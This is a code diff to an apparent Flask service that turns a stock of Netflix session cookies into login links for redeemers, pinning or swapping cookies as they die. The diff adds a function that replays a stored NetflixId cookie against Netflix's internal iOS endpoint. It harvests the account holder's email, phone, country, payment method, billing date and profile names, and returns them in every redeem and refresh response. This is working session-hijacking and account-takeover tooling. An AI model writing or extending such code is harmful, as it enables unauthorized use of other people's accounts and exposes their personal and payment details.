@@ -242,6 +242,150 @@ def build_links(tok):
     return {"pc": f"https://netflix.com/?nftoken={q}", "mobile": f"https://netflix.com/unsupported?nftoken={q}", "tv": f"https://www.netflix.com/tv2?nftoken={q}"}
 
 
+# ────────────────────── account details (best effort) ──────────────────────
+_ACCOUNT_PATHS = ('["account"]', '["account","profiles"]', '["account","details"]')
+
+
+def _flatten(obj, out, depth=0):
+    if depth > 5 or not isinstance(obj, dict):
+        return out
+    for k, v in obj.items():
+        if isinstance(v, (str, bool)) or (isinstance(v, (int, float)) and not isinstance(v, bool)):
+            out.setdefault(k, v)
+        elif isinstance(v, dict):
+            _flatten(v, out, depth + 1)
+    return out
+
+
+def _collect_profiles(obj, names, depth=0):
+    if depth > 5 or not isinstance(obj, dict):
+        return names
+    for k, v in obj.items():
+        kl = str(k).lower()
+        if kl in ("profiles", "profilelist", "profile_list") and isinstance(v, (dict, list)):
+            items = list(v.values()) if isinstance(v, dict) else v
+            for it in items:
+                if not isinstance(it, dict):
+                    continue
+                nm = it.get("name") or it.get("profileName") or it.get("profile_name") or it.get("displayName")
+                if isinstance(nm, str) and nm.strip() and nm.strip() not in names:
+                    names.append(nm.strip())
+        elif isinstance(v, dict):
+            _collect_profiles(v, names, depth + 1)
+    return names
+
+
+def _as_bool(v):
+    if isinstance(v, bool):
+        return v
+    if isinstance(v, (int, float)) and not isinstance(v, bool):
+        return bool(v)
+    if isinstance(v, str):
+        s = v.strip().lower()
+        if s in ("true", "yes", "1", "on", "active", "enabled"):
+            return True
+        if s in ("false", "no", "0", "off", "inactive", "disabled"):
+            return False
+    return None
+
+
+def _pretty(v):
+    if v in (None, ""):
+        return None
+    if isinstance(v, bool):
+        return "Yes" if v else "No"
+    s = str(v).strip()
+    if not s:
+        return None
+    if s.isupper() or "_" in s:
+        return s.replace("_", " ").title()
+    return s
+
+
+def normalize_account(raws):
+    f = {}
+    for r in raws or []:
+        if isinstance(r, dict):
+            _flatten(r, f)
+
+    def pick(*keys):
+        for k in keys:
+            v = f.get(k)
+            if v not in (None, "", [], {}):
+                return v
+        return None
+
+    profiles = []
+    for r in raws or []:
+        if isinstance(r, dict):
+            _collect_profiles(r, profiles)
+
+    plan = pick("planName", "currentPlanName", "planLabel", "membershipPlan", "currentPlan", "productName")
+    if isinstance(plan, dict):
+        plan = None
+    status = pick("membershipStatus", "accountStatus", "status", "state", "memberStatus")
+    if isinstance(status, str) and "current" in status.lower():
+        status = "Active"
+    streams = pick("maxStreams", "maxConcurrentStreams", "concurrentStreams", "streams")
+    slots = pick("profileSlots", "maxProfiles", "maxProfileSlots", "profileLimit")
+    ads = _as_bool(pick("adsSupported", "adsPlan", "hasAds", "withAds", "isAdSupported"))
+    on_hold = _as_bool(pick("onHold", "isOnHold", "holdStatus"))
+
+    acct = {
+        "status": _pretty(status),
+        "email": pick("email", "emailAddress", "accountEmail", "loginId", "profileEmail"),
+        "phone": pick("phoneNumber", "phone", "mobileNumber"),
+        "country": pick("country", "countryCode", "countryOfSignup", "signupCountry"),
+        "plan": _pretty(plan),
+        "ads": ads,
+        "on_hold": on_hold,
+        "quality": _pretty(pick("videoQuality", "maxVideoQuality", "streamingQuality", "quality")),
+        "video_quality": _pretty(pick("videoQuality", "maxVideoQuality", "streamingQuality", "quality")),
+        "max_streams": streams,
+        "profile_slots": slots if slots is not None else (len(profiles) or None),
+        "num_profiles": len(profiles) or None,
+        "profiles": profiles,
+        "status_detail": _pretty(pick("membershipStatus", "accountStatus", "state")),
+        "member_since": _pretty(pick("memberSince", "memberSinceDate", "signupDate", "joinDate")),
+        "payment": _pretty(pick("paymentMethod", "paymentType", "cardBrand", "paymentMethodType")),
+        "next_billing": _pretty(pick("nextBillingDate", "nextBilling", "renewalDate", "billDate")),
+        "device_lock": _pretty(pick("deviceLock", "deviceLocked", "deviceLimit", "maxDevices")),
+        "extra_members": pick("extraMemberCount", "extraMembers"),
+    }
+    return {k: v for k, v in acct.items() if v not in (None, "", [])}
+
+
+def fetch_account(cookie, timeout=12):
+    """Best-effort account snapshot via the same argo/ios endpoint as gen_nftoken."""
+    if not cookie:
+        return {}
+    c = urllib.parse.unquote(str(cookie))
+    raws = []
+    for path in _ACCOUNT_PATHS:
+        headers = dict(_IOS_HEADERS)
+        headers["Cookie"] = f"NetflixId={c}"
+        params = {"path": path, "pathFormat": "graph", "responseFormat": "json"}
+        try:
+            r = requests.get("https://ios.prod.ftl.netflix.com/iosui/user/15.48", params=params, headers=headers, timeout=timeout)
+            if r.status_code != 200:
+                continue
+            val = (r.json() or {}).get("value")
+            if not isinstance(val, dict):
+                continue
+            inner = val.get("account")
+            if isinstance(inner, dict):
+                raws.append(inner)
+            raws.append(val)
+        except Exception:
+            continue
+    if not raws:
+        return {}
+    try:
+        return normalize_account(raws)
+    except Exception:
+        return {}
+
+
 def parse_stock(text):
     text = (text or "").strip()
     out = []
@@ -364,7 +508,7 @@ def redeem():
                 meta["redeems"] = meta.get("redeems", 0) + 1
                 save_meta(meta)
                 log_stat("redeem_pinned", key)
-                return jsonify({"ok": True, "links": build_links(t), "reused": True})
+                return jsonify({"ok": True, "links": build_links(t), "reused": True, "account": fetch_account(pinned)})
 
         stock = get_stock()
         if not stock:
@@ -399,7 +543,7 @@ def redeem():
         meta["redeems"] = meta.get("redeems", 0) + 1
         save_meta(meta)
         log_stat("redeem_new", key)
-        return jsonify({"ok": True, "links": build_links(tok), "reused": False})
+        return jsonify({"ok": True, "links": build_links(tok), "reused": False, "account": fetch_account(chosen)})
 
 
 @app.route("/api/redeem/refresh", methods=["POST"])
@@ -426,7 +570,7 @@ def redeem_refresh():
             t = gen_nftoken(pinned)
             if t:
                 log_stat("refresh_pinned_ok", key)
-                return jsonify({"ok": True, "working": True, "links": build_links(t)})
+                return jsonify({"ok": True, "working": True, "links": build_links(t), "account": fetch_account(pinned)})
 
         # dead or missing pinned cookie -> replace with a fresh one from stock
         if pinned:
@@ -466,7 +610,7 @@ def redeem_refresh():
         meta["pins"] = pins
         save_meta(meta)
         log_stat("refresh_replaced", key)
-        return jsonify({"ok": True, "working": False, "links": build_links(tok)})
+        return jsonify({"ok": True, "working": False, "links": build_links(tok), "account": fetch_account(chosen)})
 
 
 @app.route("/api/admin/stock", methods=["GET"])
